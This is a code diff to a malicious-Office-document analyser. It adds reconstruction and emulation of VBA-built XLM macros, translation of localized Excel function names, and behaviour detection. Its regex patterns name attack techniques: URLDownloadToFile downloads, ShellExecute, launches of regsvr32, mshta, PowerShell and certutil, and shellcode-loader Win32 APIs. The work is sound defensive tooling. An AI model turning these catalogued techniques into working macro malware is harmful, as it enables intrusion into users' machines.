         "name": "XLM macros", "type": "xlm", "source_code": "\n".join(raw)[:2_000_000],
@@ -21565,10 +23573,8 @@ def _doc_sheet_cells(root: Any, shared: list[str]) -> dict[str, str]:
     return cells
 
 
-def _doc_excel(ctx: AnalysisContext, layer: Layer, pkg: _DocPkg, data: bytes, subtype: str,
-               rels: list[dict]) -> list[Child]:
-    """Workbook: sheets/state, defined names, hidden rows/cols, links, connections, DDE, XLM."""
-    children: list[Child] = []
+def _doc_wb_sheets(pkg: _DocPkg, rels: list[dict]) -> tuple[list[dict], list[dict]]:
+    """Workbook sheets [{sheet,state,type,part}] (in tab order) and defined names."""
     by_id = {r["id"]: r for r in rels if r["source"] == "xl/workbook.xml"}
     sheets: list[dict] = []
     names: list[dict] = []
@@ -21592,13 +23598,25 @@ def _doc_excel(ctx: AnalysisContext, layer: Layer, pkg: _DocPkg, data: bytes, su
         if pkg.get("xl/workbook.bin") is not None:
             for p in pkg.names("xl/macrosheets/"):
                 sheets.append({"sheet": p.rsplit("/", 1)[-1], "state": "unknown", "type": "macrosheet", "part": p})
-    # shared strings
+    return sheets, names
+
+
+def _doc_shared_strings(pkg: _DocPkg) -> list[str]:
     shared: list[str] = []
     sroot = _doc_xml(pkg.get("xl/sharedStrings.xml"))
     if sroot is not None:
         for si in sroot:
             if _doc_ln(si.tag) == "si":
                 shared.append(_doc_text_of(si))
+    return shared
+
+
+def _doc_excel(ctx: AnalysisContext, layer: Layer, pkg: _DocPkg, data: bytes, subtype: str,
+               rels: list[dict]) -> list[Child]:
+    """Workbook: sheets/state, defined names, hidden rows/cols, links, connections, DDE, XLM."""
+    children: list[Child] = []
+    sheets, names = _doc_wb_sheets(pkg, rels)
+    shared = _doc_shared_strings(pkg)
     lure_text = " ".join(shared[:5000])
     for m in _DOC_LURE_RE.finditer(lure_text):
         _doc_add_lure(ctx, "enable_content", m.group(0), "xl/sharedStrings.xml")
@@ -21695,6 +23713,497 @@ def _doc_excel(ctx: AnalysisContext, layer: Layer, pkg: _DocPkg, data: bytes, su
             if s.get("state") in ("hidden", "veryHidden"):
                 _doc_add_lure(ctx, "hidden_sheet", f"{s['type']} '{s['sheet']}' is {s['state']}", "xl/workbook.xml")
     return children
+
+
+# --- VBA-built XLM (FormulaLocal into an Excel4MacroSheet) + localized XLM -----------------------
+
+# Localized Excel function names -> English (IT, DE, FR, ES, PT).  Only applied to an
+# identifier that is followed by "(" (constants TRUE/FALSE separately), so English
+# formulas pass through unchanged.
+_DOC_XLM_LOCAL_FN = {
+    # Italian
+    "SE": "IF", "E": "AND", "O": "OR", "NON": "NOT", "VAL.NUMERO": "ISNUMBER", "VAL.ERRORE": "ISERROR",
+    "VAL.ERR": "ISERR", "RICERCA": "SEARCH", "TROVA": "FIND", "CHIUDI": "CLOSE", "FILE.CHIUDI": "FILE.CLOSE",
+    "RICHIAMA": "CALL", "REGISTRA": "REGISTER", "NOME.RIF": "SET.NAME", "DEFINISCI.NOME": "DEFINE.NAME",
+    "IMPOSTA.VALORE": "SET.VALUE", "INFO.AREA.DI.LAVORO": "GET.WORKSPACE", "INFO.DOCUMENTO": "GET.DOCUMENT",
+    "INFO.CELLA": "GET.CELL", "INFO.FINESTRA": "GET.WINDOW", "ATTESA": "WAIT", "ADESSO": "NOW", "OGGI": "TODAY",
+    "RIMPIAZZA": "REPLACE", "SOSTITUISCI": "SUBSTITUTE", "STRINGA.ESTRAI": "MID", "DESTRA": "RIGHT",
+    "SINISTRA": "LEFT", "LUNGHEZZA": "LEN", "INDICE": "INDEX", "CODICE.CARATT": "CHAR", "CODICE": "CODE",
+    "CONCATENA": "CONCATENATE", "TORNA": "RETURN", "TORNO": "RETURN", "RITORNO": "RETURN", "ESEGUI": "EXEC",
+    "ARRESTA": "HALT", "FORMULA.RIEMPI": "FORMULA.FILL", "VALORE": "VALUE", "TESTO": "TEXT", "CASUALE": "RAND",
+    "CASUALE.TRA": "RANDBETWEEN", "ARROTONDA": "ROUND", "VAI.A": "GOTO", "AVVISO": "ALERT", "MAIUSC": "UPPER",
+    "MINUSC": "LOWER", "ANNULLA.SPAZI": "TRIM", "CERCA.VERT": "VLOOKUP", "RIF.RIGA": "ROW", "RIF.COLONNA": "COLUMN",
+    # German
+    "WENN": "IF", "UND": "AND", "ODER": "OR", "NICHT": "NOT", "ISTZAHL": "ISNUMBER", "ISTFEHLER": "ISERROR",
+    "SUCHEN": "SEARCH", "FINDEN": "FIND", "SCHLIESSEN": "CLOSE", "AUFRUFEN": "CALL", "REGISTRIEREN": "REGISTER",
+    "ZEICHEN": "CHAR", "TEIL": "MID", "LINKS": "LEFT", "RECHTS": "RIGHT", "LÄNGE": "LEN",
+    "VERKETTEN": "CONCATENATE", "ERSETZEN": "REPLACE", "WECHSELN": "SUBSTITUTE", "JETZT": "NOW",
+    "HEUTE": "TODAY", "WARTEN": "WAIT", "AUSFÜHREN": "EXEC", "RÜCKSPRUNG": "RETURN", "ZURÜCK": "RETURN",
+    "NAMEN.ZUWEISEN": "SET.NAME", "WERT": "VALUE", "ZUFALLSZAHL": "RAND", "RUNDEN": "ROUND",
+    "ANHALTEN": "HALT", "GEHE.ZU": "GOTO", "ARBEITSBEREICH.ZUORDNEN": "GET.WORKSPACE",
+    # French
+    "SI": "IF", "ET": "AND", "OU": "OR", "ESTNUM": "ISNUMBER", "ESTERREUR": "ISERROR", "CHERCHE": "SEARCH",
+    "TROUVE": "FIND", "FERMER": "CLOSE", "APPELER": "CALL", "ENREGISTRER": "REGISTER", "CAR": "CHAR",
+    "STXT": "MID", "GAUCHE": "LEFT", "DROITE": "RIGHT", "NBCAR": "LEN", "CONCATENER": "CONCATENATE",
+    "REMPLACER": "REPLACE", "SUBSTITUE": "SUBSTITUTE", "MAINTENANT": "NOW", "AUJOURDHUI": "TODAY",
+    "ATTENDRE": "WAIT", "EXECUTER": "EXEC", "EXÉCUTER": "EXEC", "RETOUR": "RETURN", "CNUM": "VALUE",
+    "TEXTE": "TEXT", "ALEA": "RAND", "ARRONDI": "ROUND", "ARRET": "HALT", "ARRÊT": "HALT", "ALLER.A": "GOTO",
+    "DEFINIR.NOM": "SET.NAME", "DÉFINIR.NOM": "SET.NAME",
+    # Spanish
+    "Y": "AND", "NO": "NOT", "ESNUMERO": "ISNUMBER", "ESERROR": "ISERROR", "HALLAR": "SEARCH",
+    "ENCONTRAR": "FIND", "CERRAR": "CLOSE", "LLAMAR": "CALL", "REGISTRAR": "REGISTER", "CARACTER": "CHAR",
+    "CODIGO": "CODE", "EXTRAE": "MID", "IZQUIERDA": "LEFT", "DERECHA": "RIGHT", "LARGO": "LEN",
+    "CONCATENAR": "CONCATENATE", "REEMPLAZAR": "REPLACE", "SUSTITUIR": "SUBSTITUTE", "AHORA": "NOW",
+    "HOY": "TODAY", "ESPERAR": "WAIT", "EJECUTAR": "EXEC", "VOLVER": "RETURN", "VALOR": "VALUE",
+    "TEXTO": "TEXT", "ALEATORIO": "RAND", "REDONDEAR": "ROUND",
+    # Portuguese
+    "NÃO": "NOT", "ÉNÚM": "ISNUMBER", "ÉERROS": "ISERROR", "LOCALIZAR": "SEARCH", "PROCURAR": "FIND",
+    "FECHAR": "CLOSE", "CHAMAR": "CALL", "CARACT": "CHAR", "CÓDIGO": "CODE", "EXT.TEXTO": "MID",
+    "ESQUERDA": "LEFT", "DIREITA": "RIGHT", "NÚM.CARACT": "LEN", "MUDAR": "REPLACE",
+    "SUBSTITUIR": "SUBSTITUTE", "AGORA": "NOW", "HOJE": "TODAY", "AGUARDAR": "WAIT", "EXECUTAR": "EXEC",
+    "RETORNAR": "RETURN", "ÍNDICE": "INDEX", "ARRED": "ROUND",
+}
+_DOC_XLM_LOCAL_CONST = {"VERO": "TRUE", "FALSO": "FALSE", "WAHR": "TRUE", "FALSCH": "FALSE", "VRAI": "TRUE",
+                        "FAUX": "FALSE", "VERDADERO": "TRUE", "VERDADEIRO": "TRUE"}
+_DOC_XLM_IDENT_RE = re.compile(r"[A-Za-zÀ-ÖØ-öø-ÿ_][\wÀ-ÖØ-öø-ÿ.]*")
+
+
+def xlm_delocalize(formula: str) -> tuple[str, int]:
+    """Translate a localized (FormulaLocal) XLM formula to English syntax.
+
+    Function names and TRUE/FALSE are mapped (outside string literals); with ';'
+    list separators, ';' -> ',', decimal ',' -> '.', and inside array constants the
+    column separator '\\' -> ',' (rows stay ';').  Returns (formula, names translated).
+    """
+    semi = False
+    q = False
+    for ch in formula:
+        if ch == '"':
+            q = not q
+        elif ch == ";" and not q:
+            semi = True
+            break
+    out: list[str] = []
+    i, n, brace, count = 0, len(formula), 0, 0
+    while i < n:
+        ch = formula[i]
+        if ch == '"':
+            j = i + 1
+            while j < n:
+                if formula[j] == '"':
+                    if j + 1 < n and formula[j + 1] == '"':
+                        j += 2
+                        continue
+                    break
+                j += 1
+            out.append(formula[i:j + 1])
+            i = j + 1
+            continue
+        if ch == "{":
+            brace += 1
+        elif ch == "}":
+            brace = max(0, brace - 1)
+        if semi and ch == ";":
+            out.append(";" if brace else ",")
+            i += 1
+            continue
+        if semi and ch == "\\" and brace:
+            out.append(",")
+            i += 1
+            continue
+        if semi and ch == "," and i and formula[i - 1].isdigit() and i + 1 < n and formula[i + 1].isdigit():
+            out.append(".")
+            i += 1
+            continue
+        if ch.isalpha() or ch == "_":
+            m = _DOC_XLM_IDENT_RE.match(formula, i)
+            word = m.group(0) if m else ch
+            prev = formula[i - 1] if i else ""
+            j = i + len(word)
+            k = j
+            while k < n and formula[k] == " ":
+                k += 1
+            up = word.upper()
+            if prev not in "!$'" and k < n and formula[k] == "(" and up in _DOC_XLM_LOCAL_FN:
+                out.append(_DOC_XLM_LOCAL_FN[up])
+                count += 1
+            elif prev not in "!$'" and up in _DOC_XLM_LOCAL_CONST:
+                out.append(_DOC_XLM_LOCAL_CONST[up])
+                count += 1
+            else:
+                out.append(word)
+            i = j
+            continue
+        out.append(ch)
+        i += 1
+    return "".join(out), count
+
+
+_DOC_XLM_BEHAVIOURS = (
+    ("xlm_download", "XLM macro downloads a file (URLMON URLDownloadToFile)", "critical", 50,
+     ["T1105", "T1106"], "network", re.compile(r"(?i)URLDownloadToFile\w*|\burlmon\b[^\n]{0,80}Download")),
+    ("xlm_shellexecute", "XLM macro starts a program (Shell32 ShellExecute / WinExec)", "high", 40,
+     ["T1106", "T1204.002"], "execution", re.compile(r"(?i)\bShellExecute\w*|\bWinExec\b|\bCreateProcess\w*")),
+    ("xlm_lolbin", "XLM macro launches a system binary (regsvr32 / rundll32 / mshta / PowerShell / cmd)", "high",
+     40, ["T1218.010", "T1218.011", "T1059"], "execution",
+     re.compile(r"(?i)\b(regsvr32|rundll32|mshta|powershell|pwsh|cmd(?:\.exe)?\s*/[ck]|certutil|wscript|cscript)\b")),
+    ("xlm_alloc_exec", "XLM macro allocates / writes memory via Win32 APIs (shellcode loader)", "high", 40,
+     ["T1055", "T1106"], "execution",
+     re.compile(r"(?i)\b(VirtualAlloc\w*|WriteProcessMemory|RtlCopyMemory|RtlMoveMemory|CreateThread|QueueUserAPC)\b")),
+)
+
+
+def _doc_xlm_behaviour(ctx: AnalysisContext, text: str, source: str) -> list[str]:
+    """Behaviour findings for (English) XLM formula / emulation text; returns finding keys."""
+    text = text[: LIMITS["max_regex_input"]]
+    keys = []
+    for key, title, sev, score, attack, cat, rx in _DOC_XLM_BEHAVIOURS:
+        m = rx.search(text)
+        if m:
+            ctx.add_finding(key, title, sev, score, f"{m.group(0)[:80]} in {source}", attack, source, cat)
+            keys.append(key)
+    if re.search(r"(?i)\b(EXEC|CALL|REGISTER|URLDownloadToFile\w*|ShellExecute\w*|FOPEN|FWRITE\w*)\s*\(", text):
+        ctx.add_finding("xlm_exec", "XLM macro executes commands / calls Win32 APIs", "high", 35,
+                        "EXEC/CALL/REGISTER/FWRITE formulas", ["T1059", "T1106", "T1204.002"], source, "behaviour")
+        keys.append("xlm_exec")
+    _doc_add_url_iocs(ctx, text, source)
+    return keys
+
+
+def _doc_xlm_inline_arrays(formulas: list[str]) -> list[str]:
+    """Inline ``SET.NAME("x",{..})`` array constants into later ``INDEX(x,n)`` calls
+    (XLMMacroDeobfuscator cannot parse array literals and stops at them)."""
+    out: list[str] = []
+    arrays: dict[str, list[str]] = {}
+    for f in formulas:
+        for nm, items in arrays.items():
+            def _sub(m: re.Match, items: list[str] = items) -> str:
+                k = int(m.group(1))
+                return items[k - 1] if 1 <= k <= len(items) else m.group(0)
+            f = re.sub(rf"(?i)\bINDEX\(\s*{re.escape(nm)}\s*,\s*(\d+)\s*(?:,\s*1\s*)?\)", _sub, f)
+        m = re.match(r'(?is)^=\s*SET\.NAME\(\s*"([^"]{1,64})"\s*,\s*\{(.*)\}\s*\)\s*$', f)
+        if m:
+            items = re.findall(r'"(?:[^"]|"")*"|[^,;"\s][^,;]*', m.group(2))
+            if items:
+                arrays[m.group(1)] = [x.strip() for x in items]
+                f = f'=SET.NAME("{m.group(1)}",{arrays[m.group(1)][0]})'
+        out.append(f)
+    return out
+
+
+def _doc_xlm_workbook(formulas: list[str]) -> bytes:
+    """Synthetic xlsm with ``formulas`` in column A of a macro sheet and Auto_Open -> A1
+    (fed to XLMMacroDeobfuscator only; never opened by Excel)."""
+    ns = "http://schemas.openxmlformats.org/spreadsheetml/2006/main"
+    rns = "http://schemas.openxmlformats.org/officeDocument/2006/relationships"
+    pns = "http://schemas.openxmlformats.org/package/2006/relationships"
+    ct = ('<?xml version="1.0" encoding="UTF-8"?><Types xmlns="http://schemas.openxmlformats.org/package/2006/content-types">'
+          '<Default Extension="rels" ContentType="application/vnd.openxmlformats-package.relationships+xml"/>'
+          '<Default Extension="xml" ContentType="application/xml"/>'
+          '<Override PartName="/xl/workbook.xml" ContentType="application/vnd.ms-excel.sheet.macroEnabled.main+xml"/>'
+          '<Override PartName="/xl/macrosheets/sheet1.xml" ContentType="application/vnd.ms-excel.macrosheet+xml"/>'
+          '</Types>')
+    rels = (f'<?xml version="1.0"?><Relationships xmlns="{pns}"><Relationship Id="rId1" '
+            'Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/officeDocument" '
+            'Target="xl/workbook.xml"/></Relationships>')
+    wb = (f'<?xml version="1.0" encoding="UTF-8"?><workbook xmlns="{ns}" xmlns:r="{rns}"><sheets>'
+          '<sheet name="Macro1" sheetId="1" r:id="rId1"/></sheets><definedNames>'
+          '<definedName name="_xlnm.Auto_Open">Macro1!$A$1</definedName></definedNames></workbook>')
+    wrels = (f'<?xml version="1.0"?><Relationships xmlns="{pns}"><Relationship Id="rId1" '
+             'Type="http://schemas.microsoft.com/office/2006/relationships/xlMacrosheet" '
+             'Target="macrosheets/sheet1.xml"/></Relationships>')
+    rows = []
+    for i, f in enumerate(formulas[:5000], 1):
+        body = html.escape(f[1:] if f.startswith("=") else f, quote=False)
+        rows.append(f'<row r="{i}"><c r="A{i}"><f>{body}</f><v>0</v></c></row>')
+    ms = (f'<?xml version="1.0" encoding="UTF-8"?><xm:macrosheet xmlns="{ns}" '
+          f'xmlns:xm="http://schemas.microsoft.com/office/excel/2006/main"><sheetData>{"".join(rows)}'
+          '</sheetData></xm:macrosheet>')
+    buf = io.BytesIO()
+    with zipfile.ZipFile(buf, "w", zipfile.ZIP_DEFLATED) as zf:
+        for k, v in (("[Content_Types].xml", ct), ("_rels/.rels", rels), ("xl/workbook.xml", wb),
+                     ("xl/_rels/workbook.xml.rels", wrels), ("xl/macrosheets/sheet1.xml", ms)):
+            zf.writestr(k, v)
+    return buf.getvalue()
+
+
+def _doc_cell_rc(ref: str) -> tuple[int, int]:
+    m = re.match(r"\$?([A-Za-z]{1,3})\$?(\d+)", ref or "")
+    if not m:
+        return 0, 0
+    col = 0
+    for ch in m.group(1).upper():
+        col = col * 26 + ord(ch) - 64
+    return int(m.group(2)), col
+
+
+def _doc_sheet_constants(root: Any, shared: list[str], limit: int = 50000) -> list[tuple[int, int, str]]:
+    """Constant (non-formula) cells of a worksheet as (row, column, text), row-major."""
+    out = []
+    for c in root.iter():
+        if _doc_ln(c.tag) != "c":
+            continue
+        val = None
+        has_f = False
+        for sub in c:
+            ln = _doc_ln(sub.tag)
+            if ln == "f":
+                has_f = True
+            elif ln == "v":
+                val = sub.text or ""
+            elif ln == "is":
+                val = _doc_text_of(sub)
+        if has_f or val is None:
+            continue
+        t = _doc_attr(c, "t") or ""
+        if t == "s":
+            with contextlib.suppress(ValueError, IndexError):
+                val = shared[int(val)]
+        elif t == "b":
+            val = "True" if val in ("1", "true") else "False"
+        elif t in ("", "n") and re.fullmatch(r"-?\d+\.0+", val):
+            val = val.split(".")[0]
+        r, col = _doc_cell_rc(_doc_attr(c, "r") or "")
+        out.append((r, col, val))
+        if len(out) >= limit:
+            break
+    return sorted(out, key=lambda x: (x[0], x[1]))
+
+
+_DOC_VBA_FOREACH_RE = re.compile(
+    r"(?im)^[ \t]*For[ \t]+Each[ \t]+(\w+)[ \t]+In[ \t]+(?:(?:ThisWorkbook|ActiveWorkbook|Application)\.)?"
+    r"(?:Sheets|Worksheets)\(\s*([^)\n]+?)\s*\)\s*\.\s*(?:UsedRange|Cells)(?:\s*\.\s*SpecialCells\([^)\n]*\))?[ \t]*$")
+
+
+def _doc_vb_literal(s: str) -> str:
+    """VB string expression for ``s`` (ChrW() for control / non-ASCII characters)."""
+    parts: list[str] = []
+    buf = []
+    for ch in s:
+        o = ord(ch)
+        if 32 <= o < 127:
+            buf.append('""' if ch == '"' else ch)
+        else:
+            if buf:
+                parts.append('"' + "".join(buf) + '"')
+                buf = []
+            parts.append(f"ChrW({o})")
+    if buf or not parts:
+        parts.append('"' + "".join(buf) + '"')
+    return " & ".join(parts)
+
+
+def _doc_vba_function_src(code: str, name: str) -> str | None:
+    m = re.search(rf"(?ims)^[ \t]*(?:(?:Public|Private|Static)[ \t]+)*Function[ \t]+{re.escape(name)}\b.*?"
+                  r"^[ \t]*End[ \t]+Function\b", code)
+    return m.group(0) if m else None
+
+
+def _doc_vba_cell_transform(code: str) -> dict | None:
+    """Find 'For Each c In Sheets(n).UsedRange...: acc = acc & f(c, c.Column): Next' (+ Split)."""
+    m = _DOC_VBA_FOREACH_RE.search(code)
+    if not m:
+        return None
+    var, idx_expr = m.group(1), m.group(2).strip()
+    end = re.search(r"(?im)^[ \t]*Next\b", code[m.end():])
+    if not end:
+        return None
+    body = code[m.end(): m.end() + end.start()]
+    am = re.search(r"(?im)^[ \t]*(\w+)[ \t]*=[ \t]*\1[ \t]*[&+][ \t]*(.+?)[ \t]*$", body)
+    if not am:
+        return None
+    acc, expr = am.group(1), am.group(2)
+    sm = re.search(rf'(?i)\bSplit\(\s*{re.escape(acc)}\s*,\s*"((?:[^"]|"")*)"\s*\)', code)
+    delim = sm.group(1).replace('""', '"') if sm else None
+    sheet: int | str | None = None
+    if re.fullmatch(r"\d+", idx_expr):
+        sheet = int(idx_expr)
+    elif re.fullmatch(r'"[^"]+"', idx_expr):
+        sheet = idx_expr.strip('"')
+    else:
+        vm = re.search(rf"(?im)(?:^|:)[ \t]*{re.escape(idx_expr)}[ \t]*=[ \t]*(\d+)\b", code[: m.start()]) or \
+            re.search(rf"(?im)(?:^|:)[ \t]*{re.escape(idx_expr)}[ \t]*=[ \t]*(\d+)\b", code)
+        if vm:
+            sheet = int(vm.group(1))
+    if sheet is None:
+        return None
+    # helper functions used by the expression (transitively, a few levels)
+    funcs: dict[str, str] = {}
+    todo = re.findall(r"\b([A-Za-z_]\w*)\s*\(", expr)
+    for _ in range(200):
+        if not todo:
+            break
+        fn = todo.pop()
+        if fn in funcs or fn.lower() in ("left", "right", "mid", "len", "chr", "chrw", "asc", "replace",
+                                          "strreverse", "split", "join", "ucase", "lcase", "trim", "cstr"):
+            continue
+        src = _doc_vba_function_src(code, fn)
+        if src:
+            funcs[fn] = src
+            todo += re.findall(r"\b([A-Za-z_]\w*)\s*\(", src.split("\n", 1)[-1])
+    return {"var": var, "sheet": sheet, "acc": acc, "expr": expr, "delim": delim, "functions": funcs,
+            "before_insert": bool(re.search(r"(?i)\b(?:Excel4(?:Intl)?MacroSheets|Sheets|Worksheets)\s*\.\s*Add\b"
+                                            r"[^\n]*\bBefore\s*:=", code))}
+
+
+def _doc_vba_cell_emulate(tr: dict, cells: list[tuple[int, int, str]]) -> tuple[str | None, str]:
+    """Run the cell-transform loop in the VBA emulator over ``cells``: (result, error)."""
+    emu = service("vbs_emulate")
+    if emu is None:
+        return None, "VBA emulator unavailable"
+    var = tr["var"]
+    parts = re.split(r'("(?:[^"]|"")*")', tr["expr"])
+    for i in range(0, len(parts), 2):
+        p = re.sub(rf"(?i)\b{re.escape(var)}\s*\.\s*Column\b", "npaC(npaI)", parts[i])
+        p = re.sub(rf"(?i)\b{re.escape(var)}\s*\.\s*Row\b", "npaR(npaI)", p)
+        p = re.sub(rf"(?i)\b{re.escape(var)}\s*\.\s*(?:Value2?|Text|Formula)\b", "npaV(npaI)", p)
+        parts[i] = re.sub(rf"(?i)(?<![\w.]){re.escape(var)}\b(?!\s*\.)", "npaV(npaI)", p)
+    expr = "".join(parts)
+    n = len(cells)
+    lines = list(tr["functions"].values()) + [f"Dim npaV({n}), npaC({n}), npaR({n})"]
+    for i, (r, c, v) in enumerate(cells):
+        lines.append(f"npaV({i}) = {_doc_vb_literal(v)}: npaC({i}) = {c}: npaR({i}) = {r}")
+    acc = "npaAcc"
+    lines += [f"For npaI = 0 To {n - 1}", f"{acc} = {acc} & {expr}", "Next", f"Debug.Print {acc}"]
+    try:
+        res = emu("\n".join(lines) + "\n", timeout_s=LIMITS["emulator_timeout_s"], vba=True) or {}
+    except Exception as exc:  # noqa: BLE001 - other area's emulator
+        return None, f"emulator failed: {type(exc).__name__}"
+    out = [o for o in (res.get("output") or []) if o]
+    if not out:
+        return None, str(res.get("error") or "no output")[:200]
+    return out[-1], ""
+
+
+def _doc_vba_xlm_rebuild(ctx: AnalysisContext, layer: Layer, pkg: _DocPkg, rels: list[dict]) -> list[Child]:
+    """VBA that writes XLM formulas built from worksheet cells: rebuild + emulate them."""
+    if not ctx.document.get("metadata", {}).get("vba_builds_xlm"):
+        return []
+    code = "\n".join(_doc_code_only(m.get("source_code") or "") for m in ctx.document.get("macros", [])
+                     if m.get("type") == "vba")
+    sheets, _names = _doc_wb_sheets(pkg, rels)
+    shared = _doc_shared_strings(pkg)
+    tr = _doc_vba_cell_transform(code)
+    nest = _doc_nesting(ctx, layer)
+    sheet_cells: list[tuple[dict, list]] = []
+    for s in sheets:
+        root = _doc_xml(pkg.get(s.get("part") or "")) if s.get("part") else None
+        sheet_cells.append((s, _doc_sheet_constants(root, shared) if root is not None else []))
+    target = None
+    if tr is not None:
+        if isinstance(tr["sheet"], str):
+            target = next((x for x in sheet_cells if x[0]["sheet"].lower() == tr["sheet"].lower()), None)
+        else:
+            order = [tr["sheet"] - 1, tr["sheet"]] if tr["before_insert"] else [tr["sheet"], tr["sheet"] - 1]
+            for k in order:
+                if 1 <= k <= len(sheet_cells) and sheet_cells[k - 1][1]:
+                    target = sheet_cells[k - 1]
+                    break
+    formulas: list[str] = []
+    note = ""
+    if tr is not None and target is not None:
+        result, err = _doc_vba_cell_emulate(tr, target[1])
+        if result:
+            pieces = result.split(tr["delim"]) if tr["delim"] else [result]
+            pieces = [p.strip() for p in pieces if p.strip()]
+            looks = [p for p in pieces if re.match(r"^=?\s*[A-Za-zÀ-ÿ_][\wÀ-ÿ.]*\s*\(", p)]
+            if pieces and len(looks) >= max(1, len(pieces) // 2):
+                formulas = [p if p.startswith("=") else "=" + p for p in pieces]
+            else:
+                note = "VBA cell transform ran but did not produce XLM formulas"
+        else:
+            note = f"VBA cell transform not emulated: {err}"
+    elif tr is None:
+        note = "VBA cell-transform loop not recognised"
+    else:
+        note = f"sheet {tr['sheet']} referenced by the VBA loop not found"
+    if note:
+        layer.notes.append(note)
+        ctx.audit_event("documents", "vba-xlm rebuild", note)
+    if not formulas:
+        # Fallback: the raw cell constants the macro reads, for the analyst / IOC extraction.
+        pick = target or next((x for x in sheet_cells if x[1]), None)
+        if not pick:
+            return []
+        text = "\n".join(f"{_doc_col_name(c)}{r}\t{v}" for r, c, v in pick[1][:20000])
+        return [Child(data=text.encode("utf-8", "replace"), technique="Worksheet cell constants read by VBA",
+                      engine="documents", kind="script", lang="text", name=f"cells of {pick[0]['sheet']}",
+                      source=f"worksheet {pick[0]['sheet']} ({pick[0].get('part', '')})",
+                      meta={"container_nesting": nest})]
+    english = []
+    translated = 0
+    for f in formulas:
+        e, k = xlm_delocalize(f)
+        english.append(e)
+        translated += k
+    if not re.match(r"(?i)^=\s*(RETURN|HALT)\s*\(", english[-1]):
+        english.append("=RETURN()")
+    raw, emu, err = _doc_xlm_emulate(ctx, _doc_xlm_workbook(_doc_xlm_inline_arrays(english)), "xlsm")
+    if err:
+        layer.notes.append(f"XLM emulation of the VBA-built formulas: {err}")
+    sname = target[0]["sheet"] if target else "?"
+    head = [f"' XLM formulas rebuilt from VBA: cell constants of sheet '{sname}' ({len(target[1]) if target else 0}"
+            f" cells) -> {tr['expr'].strip()[:120]}" + (f" -> Split(..., \"{tr['delim']}\")" if tr and tr["delim"] else ""),
+            f"' {len(formulas)} formula(s); {translated} localized name(s) translated to English"]
+    text = "\n".join(head + ["", "' ---- formulas as written by the macro (FormulaLocal) ----"] + formulas +
+                     ["", "' ---- English formulas ----"] + english +
+                     ["", "' ---- emulated (deobfuscated) formulas ----"] + emu) + "\n"
+    source = "XLM macro rebuilt from VBA"
+    keys = _doc_xlm_behaviour(ctx, "\n".join(english + emu), source)
+    ctx.add_finding("vba_xlm_rebuilt", "Hidden XLM macro reconstructed from VBA + worksheet cells", "high", 30,
+                    f"{len(formulas)} formula(s) decoded from {len(target[1]) if target else 0} cells of sheet "
+                    f"'{sname}'" + (f"; behaviours: {', '.join(keys)}" if keys else ""),
+                    ["T1027", "T1140", "T1059"], source, "obfuscation")
+    idx = len(ctx.document.setdefault("macros", []))
+    ctx.document["macros"].append({
+        "name": "XLM macros (built by VBA)", "type": "xlm", "source_code": "\n".join(formulas)[:2_000_000],
+        "deobfuscated": "\n".join(emu or english)[:2_000_000], "triggers": [],
+        "suspicious": sorted({m.group(1).upper() for m in re.finditer(
+            r"(?i)\b(EXEC|CALL|REGISTER|URLDownloadToFile\w*|ShellExecute\w*|FOPEN|FWRITE\w*|CHAR|SET\.NAME)\s*\(",
+            "\n".join(english + emu))}), "stomped": False, "pcode": None, "layer_id": None})
+    ctx.document.setdefault("xlm", []).append({"sheet": "(created by VBA)", "state": "hidden", "type": "macrosheet",
+                                               "auto_open": [], "rebuilt_from": sname, "formulas": len(formulas)})
+    return [Child(data=text.encode("utf-8", "replace"), technique="VBA-built XLM macro reconstruction",
+                  engine="documents:vba-xlm", kind="script", lang="xlm", name="XLM macros (built by VBA)",
+                  source=source, meta={"doc_macro_ref": idx, "container_nesting": nest})]
+
+
+def _doc_col_name(col: int) -> str:
+    s = ""
+    while col > 0:
+        col, r = divmod(col - 1, 26)
+        s = chr(65 + r) + s
+    return s
+
+
+def _doc_shape_macros(ctx: AnalysisContext, pkg: _DocPkg) -> None:
+    """Pictures / shapes / form controls that run a macro when clicked (macro="..." / FmlaMacro)."""
+    found: list[tuple[str, str]] = []
+    for nm in pkg.names("xl/drawings/") + pkg.names("xl/ctrlProps/"):
+        txt = (pkg.get(nm) or b"")[:_DOC_MAX_XML_BYTES].decode("utf-8", "replace")
+        for m in re.finditer(r'(?i)\bmacro="([^"]{1,200})"|<x:FmlaMacro>([^<]{1,200})</x:FmlaMacro>|'
+                             r'\bfmlaMacro="([^"]{1,200})"', txt):
+            val = (m.group(1) or m.group(2) or m.group(3) or "").strip()
+            if val and (nm, val) not in found:
+                found.append((nm, val))
+    if not found:
+        return
+    macros = ctx.document.get("macros", [])
+    risky = False
+    for _nm, val in found:
+        proc = val.split("!")[-1]
+        mod, _, sub = proc.rpartition(".")
+        for m in macros:
+            if m.get("type") == "vba" and (not mod or m.get("name", "").lower() == mod.lower()):
+                if re.search(rf"(?im)^\s*(?:Public\s+|Private\s+)?Sub\s+{re.escape(sub)}\b", m.get("source_code") or ""):
+                    m.setdefault("click_triggers", []).append(sub)
+                    risky = risky or bool(m.get("exec_evidence")) or bool(_doc_vba_xlm_build(m.get("source_code") or ""))
+    ctx.document.setdefault("shape_macros", []).extend({"part": nm, "macro": val} for nm, val in found[:50])
+    for nm, val in found[:5]:
+        _doc_add_lure(ctx, "clickable_shape_macro", f"shape runs macro {val}", nm)
+    ctx.add_finding("doc_shape_macro", "Picture / shape runs a macro when clicked", "medium" if risky else "low",
+                    15 if risky else 5, ", ".join(v for _, v in found[:5]), ["T1204.002", "T1137"],
+                    found[0][0], "delivery")
 
 
 def _doc_ppt(ctx: AnalysisContext, layer: Layer, pkg: _DocPkg, rels: list[dict]) -> int:
@@ -21887,6 +24396,8 @@ def _doc_ooxml_analyze(ctx: AnalysisContext, layer: Layer, data: bytes, pkg: _Do
     if any(n.lower().endswith("vbaproject.bin") for n in pkg.parts) or flavor != "ooxml" or \
             b"vbaProject" in data[:4096] or subtype.endswith("m"):
         children += _doc_vba(ctx, layer, data, layer.name or f"document.{subtype}")
+        _doc_shape_macros(ctx, pkg)
+        children += _doc_vba_xlm_rebuild(ctx, layer, pkg, rels)
     return children
 
 
@@ -21918,6 +24429,20 @@ def _doc_ole_metadata(ctx: AnalysisContext, ole: Any) -> None:
         _doc_add_target_ioc(ctx, tmpl, "template name in OLE SummaryInformation")
 
 
+_DOC_MSI_CLSIDS = ("000C1084-0000-0000-C000-000000000046", "000C1086-0000-0000-C000-000000000046",
+                   "000C1082-0000-0000-C000-000000000046")
+
+
